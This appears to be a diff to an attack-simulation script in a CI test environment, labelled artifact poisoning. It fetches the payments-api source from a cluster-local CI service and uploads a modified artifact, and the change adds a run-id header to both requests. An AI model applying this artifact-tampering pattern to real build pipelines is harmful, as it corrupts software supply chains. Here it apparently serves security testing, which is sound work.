@@ -5,11 +5,19 @@ echo "[attack-artifact-poisoning] Fetching canonical source and uploading modifi
 python3 - <<'PY'
 import hashlib
 import json
+import os
 import urllib.request
 from pathlib import Path
 
+run_id = os.getenv("CI_RUN_ID", "none")
+
 checkout_url = "http://ci-services.ci-system.svc.cluster.local:8000/git/checkout?repo=payments-api&ref=main"
-with urllib.request.urlopen(checkout_url, timeout=10) as resp:
+checkout_req = urllib.request.Request(
+    checkout_url,
+    headers={"X-Run-Id": run_id},
+    method="GET",
+)
+with urllib.request.urlopen(checkout_req, timeout=10) as resp:
     checkout = json.loads(resp.read().decode("utf-8"))
 
 source_content = checkout.get("source_content", "")
@@ -33,7 +41,10 @@ upload_url = "http://ci-services.ci-system.svc.cluster.local:8000/artifacts/uplo
 req = urllib.request.Request(
     upload_url,
     data=json.dumps(payload).encode("utf-8"),
-    headers={"Content-Type": "application/json"},
+    headers={
+        "Content-Type": "application/json",
+        "X-Run-Id": run_id,
+    },
     method="POST",
 )
 with urllib.request.urlopen(req, timeout=10) as resp:
